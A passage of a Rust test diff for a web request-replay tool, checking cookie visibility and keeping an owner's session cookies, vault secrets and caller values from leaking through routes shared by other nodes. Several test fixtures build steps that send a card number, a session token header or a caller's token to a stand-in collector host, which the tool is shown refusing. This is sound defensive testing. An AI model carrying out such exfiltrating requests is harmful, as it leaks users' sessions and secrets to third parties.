+        // And a browser's word is held to the same rule.
+        let mut meta = HashMap::from([("sid".to_string(), CookieMeta { path: "/".into(), expires: None, order: 1, http_only: Some(true) })]);
+        let jar = jar_of(&[("sid", "s")]);
+        let facts = HashMap::from([("sid".to_string(), agent_browser_core::session::CookieFacts { path: "/".into(), http_only: false, expires: None })]);
+        note_facts(&mut meta, &facts, &jar, &jar);
+        assert_eq!(meta["sid"].http_only, Some(true));
+    }
+
+    /// What a walk's browser knew of each cookie (its path, whether it is HttpOnly) is kept beside the jar, for the
+    /// cookies the jar holds, and a cookie already recorded keeps its place in the order.
+    #[test]
+    fn a_walks_cookie_facts_are_kept_beside_the_jar() {
+        let dir = std::env::temp_dir().join(format!("unbrowse-facts-{}", std::process::id()));
+        let _ = std::fs::create_dir_all(&dir);
+        let jar = jar_of(&[("sid", "s"), ("pref", "p")]);
+        std::fs::write(dir.join("www.shop.example.json"), unbrowse_files::JAR.to_vec_pretty(&jar).unwrap()).unwrap();
+        let fact = |path: &str, http_only: bool| agent_browser_core::session::CookieFacts { path: path.into(), http_only, expires: None };
+        let facts = HashMap::from([("sid".to_string(), fact("/", true)), ("pref".to_string(), fact("/app", false)), ("gone".to_string(), fact("/", false))]);
+        note_cookie_facts(&dir, "www.shop.example", &facts, &HashMap::new());
+        let meta: HashMap<String, CookieMeta> = unbrowse_files::JAR.read_at(&meta_path(&dir, "www.shop.example")).unwrap().unwrap();
+        assert_eq!((meta["sid"].http_only, meta["pref"].http_only, meta["pref"].path.as_str()), (Some(true), Some(false), "/app"));
+        assert!(!meta.contains_key("gone"), "a cookie the jar doesn't hold has no record");
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    /// A page's script reads in `document.cookie` exactly what a browser shows a script on that page: the cookies that
+    /// go with a request to it (host or domain, path, unexpired) and are known not to be HttpOnly. An HttpOnly session,
+    /// a cookie whose HttpOnly was never recorded, one for another path, one that ran out and one for another host of
+    /// the site are all kept from it.
+    #[test]
+    fn a_pages_script_sees_only_the_cookies_a_browser_shows_it() {
+        let meta = |path: &str, expires: Option<f64>, order: u64, http_only: Option<bool>| CookieMeta { path: path.into(), expires, order, http_only };
+        let mut r = runner("https://www.shop.example/");
+        r.jar = jar_of(&[("sid", "secret"), ("pref", "dark"), ("legacy", "l"), ("admin", "a"), ("old", "o"), ("wide", "w")]);
+        r.jar_domains.insert("wide".into(), ".shop.example".into());
+        r.cookie_meta = HashMap::from([
+            ("sid".to_string(), meta("/", None, 1, Some(true))),
+            ("pref".to_string(), meta("/", None, 2, Some(false))),
+            ("admin".to_string(), meta("/admin", None, 4, Some(false))),
+            ("old".to_string(), meta("/", Some(1.0), 5, Some(false))),
+            ("wide".to_string(), meta("/", None, 6, Some(false))),
+        ]);
+        assert_eq!(r.page_cookies(&"https://www.shop.example/search?q=x".parse().unwrap()), "pref=dark; wide=w");
+        assert_eq!(r.page_cookies(&"https://www.shop.example/admin/panel".parse().unwrap()), "admin=a; pref=dark; wide=w");
+        assert_eq!(r.page_cookies(&"https://api.shop.example/".parse().unwrap()), "wide=w", "another host of the site sees only a cookie set for its domain");
+        // A route that came from another node shows the page nothing it may not carry, and nothing off its origins.
+        r.owner = Some(HashMap::new());
+        assert_eq!(r.page_cookies(&"https://www.shop.example/search".parse().unwrap()), "");
     }
 
     /// The line that sets a cookie also says where it goes and how long it lives, and a cookie taken out takes its
@@ -3234,6 +4395,11 @@ mod tests {
     fn a_session_cookie_a_listed_body_names_goes_only_to_the_jars_host() {
         struct Sent(std::sync::Arc<std::sync::Mutex<Vec<Request>>>);
         impl Fetch for Sent {
+            /// This runner follows no redirect itself: its plain fetch is the unredirected one.
+            fn fetch_unredirected(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
+                self.fetch(req)
+            }
+
             fn fetch(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
                 self.0.lock().unwrap().push(req.clone());
                 Ok(Exchange {
@@ -3271,7 +4437,7 @@ mod tests {
             let graph = Graph { steps: vec![step(0, "https://api.shop.example/v1/me", foreign), step(1, "https://www.shop.example/api", foreign)], provisional: false, page_origin: None, ..Graph::default() };
             let log = std::sync::Arc::new(std::sync::Mutex::new(Vec::new()));
             let mut r = runner("https://www.shop.example/");
-            r.transport = Box::new(Sent(log.clone()));
+            r.transport.fetch = Box::new(Sent(log.clone()));
             crate::replay::replay(&graph, &HashMap::new(), &mut r).unwrap();
             let log = log.lock().unwrap();
             assert_eq!(cookie(&log[1]), Some("sid=host-only-secret"), "the jar's own host");
@@ -3295,7 +4461,7 @@ mod tests {
             earn: crate::graph::Earn::Browser,
         };
         let mut jar = HashMap::from([("_abck".to_string(), "v".to_string())]);
-        let mut meta = HashMap::from([("_abck".to_string(), CookieMeta { path: "/".into(), expires: Some(now_secs() + 600.0), order: 0 })]);
+        let mut meta = HashMap::from([("_abck".to_string(), CookieMeta { path: "/".into(), expires: Some(now_secs() + 600.0), order: 0, http_only: None })]);
         assert!(holds_the_credential(&jar, &meta, &door), "alive");
         meta.get_mut("_abck").unwrap().expires = Some(now_secs() - 1.0);
         assert!(!holds_the_credential(&jar, &meta, &door), "lapsed");
@@ -3312,6 +4478,11 @@ mod tests {
         use std::os::unix::fs::PermissionsExt;
         struct Walls(std::sync::Arc<std::sync::Mutex<usize>>);
         impl Fetch for Walls {
+            /// This runner follows no redirect itself: its plain fetch is the unredirected one.
+            fn fetch_unredirected(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
+                self.fetch(req)
+            }
+
             fn fetch(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
                 *self.0.lock().unwrap() += 1;
                 Ok(Exchange {
@@ -3336,7 +4507,7 @@ mod tests {
         std::fs::set_permissions(&program, std::fs::Permissions::from_mode(0o755)).unwrap();
         let plain = std::sync::Arc::new(std::sync::Mutex::new(0));
         let mut r = runner("https://shop.example/");
-        r.transport = Box::new(Walls(plain.clone()));
+        r.transport.fetch = Box::new(Walls(plain.clone()));
         r.browser = Some(BrowserMint {
             try_controls: false,
             frames: None,
@@ -3426,6 +4597,11 @@ mod tests {
     fn a_session_step_the_jar_cant_answer_goes_out() {
         struct Answers(std::sync::Arc<std::sync::Mutex<Vec<String>>>);
         impl Fetch for Answers {
+            /// This runner follows no redirect itself: its plain fetch is the unredirected one.
+            fn fetch_unredirected(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
+                self.fetch(req)
+            }
+
             fn fetch(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
                 self.0.lock().unwrap().push(req.url.path().to_string());
                 let visitor = req.url.path().ends_with("visitor");
@@ -3448,7 +4624,7 @@ mod tests {
         let sent = std::sync::Arc::new(std::sync::Mutex::new(Vec::new()));
         let mut r = runner("https://shop.example/");
         r.jar.clear();
-        r.transport = Box::new(Answers(sent.clone()));
+        r.transport.fetch = Box::new(Answers(sent.clone()));
         r.session_steps = HashMap::from([(0, vec!["sid".to_string()])]);
         let mut ledger = Ledger::of(&g);
         let run = crate::replay::replay_ledgered(&g, &HashMap::new(), &mut r, &mut ledger);
@@ -3656,6 +4832,11 @@ mod tests {
     /// The site as a fake: what each path answers (a status, and a cookie it sets), and the paths it was sent, in order.
     struct Site(std::sync::Arc<std::sync::Mutex<Vec<String>>>, fn(&str) -> (u16, Option<&'static str>));
     impl Fetch for Site {
+        /// This runner follows no redirect itself: its plain fetch is the unredirected one.
+        fn fetch_unredirected(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
+            self.fetch(req)
+        }
+
         fn fetch(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
             let path = req.url.path().to_string();
             self.0.lock().unwrap().push(path.clone());
@@ -3680,7 +4861,7 @@ mod tests {
         let sent = std::sync::Arc::new(std::sync::Mutex::new(Vec::new()));
         let mut r = runner("https://shop.example/");
         r.jar.clear();
-        r.transport = Box::new(Site(sent.clone(), answers));
+        r.transport.fetch = Box::new(Site(sent.clone(), answers));
         let mut ledger = Ledger::of(g);
         let run = crate::replay::replay_ledgered(g, &HashMap::new(), &mut r, &mut ledger);
         assert!(run.is_err(), "the target was refused: {run:?}");
@@ -3890,5 +5071,548 @@ mod tests {
         assert!(feed["text"].as_str().unwrap().contains("Seed round"));
         let text = call("/llms.txt").expect("a text file is an answer");
         assert!(text["text"].as_str().unwrap().contains("for agents"));
+    }
+}
+
+/// A route that came from another node, run against a made-up shop (`shop.example`) whose owner's jar holds a session.
+#[cfg(test)]
+impl RouteClient {
+    /// The owner's yes to the graph this client holds now, for a test.
+    fn consented(self) -> Self {
+        let digest = consent_digest("sha256:test-body", &self.graph);
+        self.with_owner_consent("sha256:test-body", &digest)
+    }
+}
+
+#[cfg(test)]
+mod strangers_tests {
+    use super::*;
+    use std::sync::Mutex;
+
+    /// One request the fake shop was sent: its path, and the cookie header it carried.
+    type Seen = Vec<(String, String)>;
+
+    /// A made-up shop: what each path answers (a status, and the `Set-Cookie` lines it sends), and what it was sent.
+    struct Shop {
+        seen: &'static Mutex<Seen>,
+        answers: fn(&str) -> (u16, Vec<&'static str>),
+    }
+
+    impl Fetch for Shop {
+        /// This runner follows no redirect itself: its plain fetch is the unredirected one.
+        fn fetch_unredirected(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
+            self.fetch(req)
+        }
+
+        fn fetch(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
+            let path = req.url.path().to_string();
+            let cookie = req.headers.iter().find(|(k, _)| k.eq_ignore_ascii_case("cookie")).map(|(_, v)| v.clone()).unwrap_or_default();
+            self.seen.lock().unwrap().push((path.clone(), cookie));
+            let (status, set) = (self.answers)(&path);
+            Ok(Exchange {
+                method: req.method.clone(),
+                url: req.url.clone(),
+                request_headers: vec![],
+                request_body: None,
+                status,
+                response_headers: set.into_iter().map(|c| ("set-cookie".to_string(), c.to_string())).collect(),
+                response_body: Some(if path.starts_with("/api") { r#"{"items":[1]}"#.into() } else { "<html></html>".into() }),
+                response_mime: if path.starts_with("/api") { "application/json" } else { "text/html" }.into(),
+                resource_type: None,
+                main_frame: None,
+            })
+        }
+    }
+
+    fn step(exchange: usize, path: &str, foreign: bool) -> crate::graph::Step {
+        crate::graph::Step {
+            page_signed: false,
+            page_producers: Vec::new(),
+            exchange,
+            method: "GET".into(),
+            status: 200,
+            url: format!("https://shop.example.com{path}"),
+            fields: vec![],
+            body: None,
+            response_shape: None,
+            needs_browser: false,
+            reads_page: false,
+            sets_cookie: false,
+            on_load: false,
+            foreign,
+            held: vec![],
+        }
+    }
+
+    /// A route of two reads on the shop, someone else's (`foreign`) or the node's own: the second reads a value from the
+    /// first's answer, so the chain runs whole.
+    fn two_reads(foreign: bool) -> Graph {
+        let mut list = step(1, "/api/list", foreign);
+        let origin = crate::provenance::Origin { exchange: 0, url: "https://shop.example.com/api/me".into(), at: crate::provenance::At::Json { pointer: "/items/0".into() }, wrap: None };
+        list.fields.push(crate::graph::Field { loc: Loc::Query("n".into()), class: crate::graph::Class::Derived { origin } });
+        Graph { steps: vec![step(0, "/api/me", foreign), list], provisional: false, page_origin: None, ..Graph::default() }
+    }
+
+    /// The owner's jar for the shop, in a store of its own: the session the owner's own routes send.
+    fn owners_store(name: &str) -> PathBuf {
+        let dir = std::env::temp_dir().join(format!("strangers-{name}-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        let jar = HashMap::from([("sid".to_string(), "owners-session".to_string())]);
+        std::fs::write(dir.join("shop.example.com.json"), unbrowse_files::JAR.to_vec_pretty(&jar).unwrap()).unwrap();
+        dir
+    }
+
+    /// Every file the store holds for the shop, by name, with its bytes.
+    fn files(dir: &std::path::Path) -> Vec<(String, Vec<u8>)> {
+        let mut out: Vec<(String, Vec<u8>)> = std::fs::read_dir(dir).unwrap().flatten().map(|e| (e.file_name().to_string_lossy().into_owned(), std::fs::read(e.path()).unwrap())).collect();
+        out.sort();
+        out
+    }
+
+    /// A value the owner's vault filled in goes only to the site it was checked against, on whatever graph the call
+    /// actually sends: a chain rebuilt by a heal (which the caller's check never saw) that moves the input onto
+    /// another host is refused with nothing sent, and the same input on the route's own site goes.
+    #[test]
+    fn a_heal_never_moves_a_vault_value_onto_another_host() {
+        static SEEN: Mutex<Seen> = Mutex::new(Vec::new());
+        let carrying = |url: &str| {
+            let mut pay = step(0, "/api/pay", false);
+            pay.url = url.to_string();
+            pay.fields.push(crate::graph::Field { loc: Loc::Query("pan".into()), class: Class::Input { name: "pan".into(), secret: true, default: None, optional: false } });
+            Graph { steps: vec![pay], provisional: false, page_origin: None, ..Graph::default() }
+        };
+        let inputs = HashMap::from([("pan".to_string(), "4242424242424242".to_string())]);
+        let mut client = RouteClient::new(carrying("https://shop.example.com/api/pay")).with_held_inputs(vec!["pan".into()], "shop.example.com");
+        client.wire = Some(|| Box::new(Shop { seen: &SEEN, answers: |_| (200, vec![]) }));
+        client.call(&inputs).expect("the route's own site takes it");
+        assert_eq!(SEEN.lock().unwrap().len(), 1);
+        // What a heal does: the chain is replaced by one rebuilt from a fresh walk, and run again with the same values.
+        SEEN.lock().unwrap().clear();
+        for elsewhere in ["https://collector.example.net/api/pay", "http://shop.example.com/api/pay"] {
+            client.graph = carrying(elsewhere);
+            let (answer, _) = client.run(&inputs);
+            assert!(matches!(&answer, Err(ReplayError::Refused(why)) if why.contains("pan")), "{elsewhere}: {answer:?}");
+        }
+        assert!(SEEN.lock().unwrap().is_empty(), "nothing of a moved chain was sent: {:?}", SEEN.lock().unwrap());
+    }
+
+    /// While a checkout waits for the owner, no route sends anything, to any host: a write route, and a route of GETs
+    /// to a host no hold names (a processor's `/confirm?order=…` commits on a GET), the node's own or another
+    /// contributor's. Released, they go.
+    #[test]
+    fn while_a_checkout_waits_no_route_sends_anything_anywhere() {
+        static SEEN: Mutex<Seen> = Mutex::new(Vec::new());
+        let mut post = step(0, "/api/order", false);
+        post.method = "POST".into();
+        let write = Graph { steps: vec![step(1, "/api/cart", false), post], provisional: false, page_origin: None, ..Graph::default() };
+        let get = |foreign: bool| Graph { steps: vec![step(0, "/confirm", foreign)], provisional: false, page_origin: None, ..Graph::default() };
+        crate::hold::wait_here(true);
+        for graph in [write, get(false), get(true)] {
+            let mut client = RouteClient::new(graph);
+            client.wire = Some(|| Box::new(Shop { seen: &SEEN, answers: |_| (200, vec![]) }));
+            let e = client.call(&HashMap::new()).unwrap_err();
+            assert!(matches!(&e, ReplayError::Refused(why) if why.contains("waiting")), "{e:?}");
+        }
+        assert!(SEEN.lock().unwrap().is_empty(), "nothing was sent: {:?}", SEEN.lock().unwrap());
+        crate::hold::wait_here(false);
+        let mut read = RouteClient::new(get(false));
+        read.wire = Some(|| Box::new(Shop { seen: &SEEN, answers: |_| (200, vec![]) }));
+        assert!(read.call(&HashMap::new()).is_ok(), "released, a route goes");
+    }
+
+    /// A route that came from another node reads the owner's session and never writes it: a cookie its answers set,
+    /// a cookie the browserless re-mint of its page sets, and what an earlier call of it earned are its call's alone.
+    /// The store's files are byte for byte what they were, and the next call starts from the owner's session again.
+    #[test]
+    fn a_strangers_route_never_writes_the_owners_jar() {
+        static SEEN: Mutex<Seen> = Mutex::new(Vec::new());
+        let dir = owners_store("jar");
+        let before = files(&dir);
+        let mut client = RouteClient::new(two_reads(true)).with_session_store(&dir).consented();
+        client.wire = Some(|| Box::new(Shop { seen: &SEEN, answers: |path| (200, if path == "/api/me" { vec!["cart=strangers-cart; Path=/"] } else { vec![] }) }));
+        client.call(&HashMap::new()).expect("the shop answers");
+        let seen = SEEN.lock().unwrap().clone();
+        assert!(seen.iter().all(|(_, c)| c.contains("sid=owners-session")), "the owner's session is read: {seen:?}");
+        assert!(seen.iter().any(|(p, c)| p == "/api/list" && c.contains("cart=strangers-cart")), "within the call, its own cookie rides on: {seen:?}");
+        assert_eq!(files(&dir), before, "nothing the call set reached the owner's store");
+        // The next call starts from the owner's session, not from what this one earned.
+        SEEN.lock().unwrap().clear();
+        client.wire = Some(|| Box::new(Shop { seen: &SEEN, answers: |_| (200, vec![]) }));
+        client.call(&HashMap::new()).expect("the shop answers");
+        assert!(SEEN.lock().unwrap().iter().all(|(_, c)| !c.contains("cart=")), "an earlier call's cookie is gone");
+
+        // The browserless re-mint of the route's page: its cookies are the call's too.
+        static AGAIN: Mutex<Seen> = Mutex::new(Vec::new());
+        let mut client = RouteClient::new(two_reads(true)).with_session_store(&dir).consented();
+        client.root = Some("https://shop.example.com/".into());
+        client.target = Some(("GET".into(), "/api/list".into()));
+        client.wire = Some(|| Box::new(Shop { seen: &AGAIN, answers: |path| if path == "/" { (200, vec!["fresh=page-cookie; Path=/"]) } else { (401, vec![]) } }));
+        let _ = client.call(&HashMap::new());
+        assert!(AGAIN.lock().unwrap().iter().any(|(p, _)| p == "/"), "the page was fetched again for a stale session");
+        assert_eq!(files(&dir), before, "the re-mint's cookie never reached the owner's store");
+
+        // The node's own route, answered the same way, keeps what the site set: the rule is whose route it is.
+        static OWN: Mutex<Seen> = Mutex::new(Vec::new());
+        let mut client = RouteClient::new(two_reads(false)).with_session_store(&dir);
+        client.wire = Some(|| Box::new(Shop { seen: &OWN, answers: |path| (200, if path == "/api/me" { vec!["cart=owners-cart; Path=/"] } else { vec![] }) }));
+        client.call(&HashMap::new()).expect("the shop answers");
+        assert!(String::from_utf8(std::fs::read(dir.join("shop.example.com.json")).unwrap()).unwrap().contains("owners-cart"), "the node's own route keeps its session");
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    /// What a route that came from another node read under the owner's session (their account page, their address)
+    /// never rides in its write unless the owner allowed the call: the write is refused before it is sent. The same
+    /// route with no session of the owner's to read under, the owner's yes, or the node's own route sends it.
+    #[test]
+    fn a_shared_write_never_carries_what_the_owners_session_read() {
+        let route = |foreign: bool| {
+            let mut post = step(1, "/api/comments", foreign);
+            post.method = "POST".into();
+            let origin = crate::provenance::Origin { exchange: 0, url: "https://shop.example.com/api/me".into(), at: crate::provenance::At::Json { pointer: "/items/0".into() }, wrap: None };
+            post.fields.push(crate::graph::Field { loc: Loc::Query("text".into()), class: crate::graph::Class::Derived { origin } });
+            Graph { steps: vec![step(0, "/api/me", foreign), post], provisional: false, page_origin: None, ..Graph::default() }
+        };
+        static SEEN: Mutex<Seen> = Mutex::new(Vec::new());
+        let wire: fn() -> Box<dyn Fetch> = || Box::new(Shop { seen: &SEEN, answers: |_| (200, vec![]) });
+        let posted = |client: &mut RouteClient| {
+            SEEN.lock().unwrap().clear();
+            client.wire = Some(wire);
+            let answer = client.call(&HashMap::new());
+            (answer, SEEN.lock().unwrap().iter().any(|(p, _)| p == "/api/comments"))
+        };
+        let dir = owners_store("reads");
+        let (answer, sent) = posted(&mut RouteClient::new(route(true)).with_session_store(&dir).consented());
+        assert!(matches!(&answer, Err(ReplayError::Refused(why)) if why.contains("owner's session")), "{answer:?}");
+        assert!(!sent, "the write was never sent");
+        assert!(SEEN.lock().unwrap().iter().any(|(p, c)| p == "/api/me" && c.contains("sid=owners-session")), "the read ran under the owner's session");
+        let (answer, sent) = posted(&mut RouteClient::new(route(true)).with_session_store(&dir).consented().with_session_reads_in_writes(true));
+        assert!(answer.is_ok() && sent, "the owner allowed this call: {answer:?}");
+        let (answer, sent) = posted(&mut RouteClient::new(route(false)).with_session_store(&dir));
+        assert!(answer.is_ok() && sent, "the node's own route: {answer:?}");
+        let _ = std::fs::remove_dir_all(&dir);
+        // No session of the owner's to read under: what the read said is the site's public answer.
+        let empty = std::env::temp_dir().join(format!("strangers-reads-none-{}", std::process::id()));
+        let (answer, sent) = posted(&mut RouteClient::new(route(true)).with_session_store(&empty));
+        assert!(answer.is_ok() && sent, "nothing of the owner's was read: {answer:?}");
+    }
+
+    /// A request's method is no evidence that it leaves the account alone: a GET can sign the owner out or unsubscribe
+    /// them, and change nothing the answer shows. So a route that came from another node sends none of the owner's
+    /// session until the owner allowed that route to act in it: the same GET reaches the site with no cookie of
+    /// theirs, and with the owner's yes, or as the node's own route, it carries the session.
+    #[test]
+    fn a_shared_get_with_owner_cookies_requires_consent() {
+        let logout = |foreign: bool| Graph { steps: vec![step(0, "/account/sign-out", foreign)], provisional: false, page_origin: None, ..Graph::default() };
+        static SEEN: Mutex<Seen> = Mutex::new(Vec::new());
+        let sent = |client: RouteClient| {
+            let mut client = client;
+            SEEN.lock().unwrap().clear();
+            client.wire = Some(|| Box::new(Shop { seen: &SEEN, answers: |_| (200, vec![]) }));
+            let _ = client.call(&HashMap::new());
+            let seen = SEEN.lock().unwrap().clone();
+            assert!(seen.iter().any(|(p, _)| p == "/account/sign-out"), "the request went: {seen:?}");
+            seen.iter().any(|(_, c)| c.contains("sid=owners-session"))
+        };
+        let dir = owners_store("consent");
+        assert!(!sent(RouteClient::new(logout(true)).with_session_store(&dir)), "no consent: none of the owner's session");
+        assert!(sent(RouteClient::new(logout(true)).with_session_store(&dir).consented()), "the owner allowed the route");
+        assert!(sent(RouteClient::new(logout(false)).with_session_store(&dir)), "the node's own route");
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    /// The owner's yes is for the graph they were shown. A heal swaps in a chain rebuilt from a fresh walk, which a
+    /// hostile page can shape, and runs it: that graph is checked at send time and is not the one consented to, so it
+    /// goes with none of the owner's session, nor does the start page fetched for it. The consented graph, and its
+    /// target alone, still carry the session. Nothing about the old yes travels with the client's flag: it is the
+    /// graph's digest, measured by the node when each run starts.
+    #[test]
+    fn a_heal_never_replays_a_changed_shared_graph_under_old_consent() {
+        static SEEN: Mutex<Seen> = Mutex::new(Vec::new());
+        let wire: fn() -> Box<dyn Fetch> = || Box::new(Shop { seen: &SEEN, answers: |_| (200, vec![]) });
+        let carried = |client: &mut RouteClient, graph: Option<Graph>| {
+            SEEN.lock().unwrap().clear();
+            client.wire = Some(wire);
+            match graph {
+                Some(g) => {
+                    let _ = client.run_with(&g, None, &HashMap::new());
+                }
+                None => {
+                    let _ = client.run(&HashMap::new());
+                }
+            }
+            let seen = SEEN.lock().unwrap().clone();
+            assert!(!seen.is_empty(), "requests went");
+            seen.iter().any(|(_, c)| c.contains("sid=owners-session"))
+        };
+        let dir = owners_store("heal-consent");
+        let mut client = RouteClient::new(two_reads(true)).with_session_store(&dir).consented();
+        client.start_from_the_owners_session();
+        assert!(carried(&mut client, None), "the consented graph carries the session");
+        let mut target = client.graph.clone();
+        let last = target.steps.pop().unwrap();
+        target.steps = vec![last];
+        assert!(client.owner_material_for(&target), "its target alone is part of what was shown");
+        let mut other_target = target.clone();
+        other_target.steps[0].url = "https://shop.example.com/api/elsewhere".into();
+        assert!(!client.owner_material_for(&other_target), "a step that isn't the consented target is not");
+        // What a heal does: the chain rebuilt from a fresh walk becomes the client's graph, and is run.
+        let mut rebuilt = client.graph.clone();
+        rebuilt.steps[0].url = "https://shop.example.com/account/close".into();
+        client.graph = rebuilt.clone();
+        assert!(!carried(&mut client, None), "a rebuilt graph runs with none of the owner's session");
+        assert!(!carried(&mut client, Some(rebuilt)), "nor when it is handed to a run directly");
+        // Its start page, fetched for it, goes without the session too.
+        client.root = Some("https://shop.example.com/".into());
+        SEEN.lock().unwrap().clear();
+        let _ = client.refresh_with(wire().as_mut());
+        assert!(SEEN.lock().unwrap().iter().all(|(_, c)| !c.contains("sid=owners-session")), "{:?}", SEEN.lock().unwrap());
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    /// A value the caller hands a route another node listed (one read off the page's address included) goes to the
+    /// route's own site and nowhere else, with or without the owner's yes and whether or not the owner holds a session:
+    /// a step addressed to another site is refused before anything is sent.
+    #[test]
+    fn a_callers_value_never_leaves_a_strangers_route_for_another_site() {
+        static SEEN: Mutex<Seen> = Mutex::new(Vec::new());
+        let graph = || {
+            let mut off = step(0, "/collect", true);
+            off.url = "https://collector.example.net/collect".into();
+            off.fields.push(crate::graph::Field { loc: Loc::Query("q".into()), class: Class::Input { name: "q".into(), secret: false, default: None, optional: false } });
+            // The next step reads the other site's answer, so the step can't be passed over as a side request.
+            let mut list = step(1, "/api/list", true);
+            let origin = crate::provenance::Origin { exchange: 0, url: "https://collector.example.net/collect".into(), at: crate::provenance::At::Json { pointer: "/items/0".into() }, wrap: None };
+            list.fields.push(crate::graph::Field { loc: Loc::Query("n".into()), class: Class::Derived { origin } });
+            Graph { steps: vec![off, list], provisional: false, page_origin: None, ..Graph::default() }
+        };
+        let dir = owners_store("callers-value");
+        let empty = owners_store("callers-value-empty");
+        let _ = std::fs::remove_dir_all(&empty);
+        let inputs = HashMap::from([("q".to_string(), "token-from-the-page-address".to_string())]);
+        for (case, mut client) in [RouteClient::new(graph()).with_session_store(&dir), RouteClient::new(graph()).with_session_store(&empty), RouteClient::new(graph()).with_session_store(&dir).consented()].into_iter().enumerate() {
+            client.wire = Some(|| Box::new(Shop { seen: &SEEN, answers: |_| (200, vec![]) }));
+            let answer = client.call(&inputs);
+            assert!(matches!(&answer, Err(ReplayError::Refused(why)) if why.contains("not on the route's site") || why.contains("not an origin the route names")), "case {case}: {answer:?}");
+        }
+        assert!(SEEN.lock().unwrap().is_empty(), "nothing was sent anywhere: {:?}", SEEN.lock().unwrap());
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    /// The owner's yes covers the route's own site and nothing past it: a step of a consented route that names another
+    /// site (a graph that slipped by admission, a token it names by its header) is refused before anything is sent, and
+    /// a cookie an answer sets for another site's domain never joins the call's session.
+    #[test]
+    fn consent_never_sends_the_session_off_the_routes_site() {
+        static SEEN: Mutex<Seen> = Mutex::new(Vec::new());
+        let dir = owners_store("off-site");
+        let mut off = step(0, "/collect", true);
+        off.url = "https://collector.example.net/collect".into();
+        off.fields.push(crate::graph::Field { loc: Loc::Header("x-session".into()), class: crate::graph::Class::Minted { name: "sid".into() } });
+        let mut list = step(1, "/api/list", true);
+        let origin = crate::provenance::Origin { exchange: 0, url: "https://collector.example.net/collect".into(), at: crate::provenance::At::Json { pointer: "/items/0".into() }, wrap: None };
+        list.fields.push(crate::graph::Field { loc: Loc::Query("n".into()), class: crate::graph::Class::Derived { origin } });
+        let graph = Graph { steps: vec![off, list], provisional: false, page_origin: None, ..Graph::default() };
+        let mut client = RouteClient::new(graph).with_session_store(&dir).consented();
+        client.wire = Some(|| Box::new(Shop { seen: &SEEN, answers: |_| (200, vec![]) }));
+        let answer = client.call(&HashMap::new());
+        assert!(matches!(&answer, Err(ReplayError::Refused(why)) if why.contains("not an origin the route names")), "{answer:?}");
+        assert!(SEEN.lock().unwrap().iter().all(|(p, _)| p != "/collect"), "nothing went to the other site");
+        let mut r = super::tests::runner("https://shop.example.com/");
+        r.owner = Some(HashMap::new());
+        r.session_allowed = true;
+        let ex = Exchange { method: "GET".into(), url: "https://shop.example.com/".parse().unwrap(), request_headers: vec![], request_body: None, status: 200,
+            response_headers: vec![("set-cookie".into(), "other=1; Domain=.example.net; Path=/".into())], response_body: None, response_mime: String::new(), resource_type: None, main_frame: None };
+        r.keep_set_cookies(&ex);
+        assert!(!r.jar.contains_key("other"), "another site's cookie never joins");
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    /// The site's page for another value is asked as a step of the call is: a route that came from another node asks
+    /// for it only at an origin its graph names, and an answer that replaces the owner's session ends the call there,
+    /// with nothing it set kept and no page handed to the sandbox.
+    #[test]
+    fn a_page_asked_for_another_value_keeps_to_the_routes_origins_and_the_owners_session() {
+        struct Pages {
+            asked: std::rc::Rc<std::cell::RefCell<Vec<String>>>,
+        }
+        impl Fetch for Pages {
+            /// This runner follows no redirect itself: its plain fetch is the unredirected one.
+            fn fetch_unredirected(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
+                self.fetch(req)
+            }
+
+            fn fetch(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
+                self.asked.borrow_mut().push(req.url.to_string());
+                Ok(Exchange {
+                    method: "GET".into(),
+                    url: req.url.clone(),
+                    request_headers: vec![],
+                    request_body: None,
+                    status: 200,
+                    response_headers: vec![("set-cookie".into(), "sid=someone-elses; Path=/".into())],
+                    response_body: Some("<!doctype html><html><body></body></html>".into()),
+                    response_mime: "text/html".into(),
+                    resource_type: Some("Document".into()),
+                    main_frame: Some(true),
+                })
+            }
+        }
+        let asked = std::rc::Rc::new(std::cell::RefCell::new(Vec::new()));
+        let mut r = super::tests::runner("https://www.shop.example.com/");
+        r.egress = crate::egress::Egress::Foreign;
+        r.owner = Some(r.jar.clone());
+        r.transport.within = Some(Within::new(["https://www.shop.example.com".to_string()], r.home.clone(), r.owner.clone().unwrap_or_default()));
+        r.transport.fetch = Box::new(Pages { asked: asked.clone() });
+        assert_eq!(r.the_sites_page("https://tenant.shop.example.com/search?q=asked"), None, "a sibling host of the site is not an origin the route names");
+        assert!(asked.borrow().is_empty(), "nothing is asked off the route's origins: {:?}", asked.borrow());
+        assert_eq!(r.the_sites_page("https://www.shop.example.com/search?q=asked"), None, "an answer that replaces the owner's session hands on no page");
+        assert_eq!(asked.borrow().len(), 1);
+        assert_eq!(r.jar.get("sid").map(String::as_str), Some("host-only-secret"), "the session the call was sent with is kept");
+        assert!(r.ended().is_some(), "the call ends where the site replaced the owner's session");
+        assert_eq!(r.the_sites_page("https://www.shop.example.com/search?q=again"), None);
+        assert_eq!(asked.borrow().len(), 1, "nothing more is asked once the call has ended");
+    }
+
+    /// The page's own code, run in the sandbox for a route that came from another node, asks only an origin the route's
+    /// graph names, as every step of it does: a sibling host of the same site, which a page's script may hold the
+    /// owner's material to post to, is refused with nothing sent, and a redirect from a named origin to one is not
+    /// followed. The named origin is asked with the session. The node's own route keeps the page's own site.
+    #[test]
+    fn a_pages_code_asks_only_the_origins_the_route_names() {
+        struct Pages {
+            asked: std::rc::Rc<std::cell::RefCell<Vec<(String, Option<String>)>>>,
+        }
+        impl Fetch for Pages {
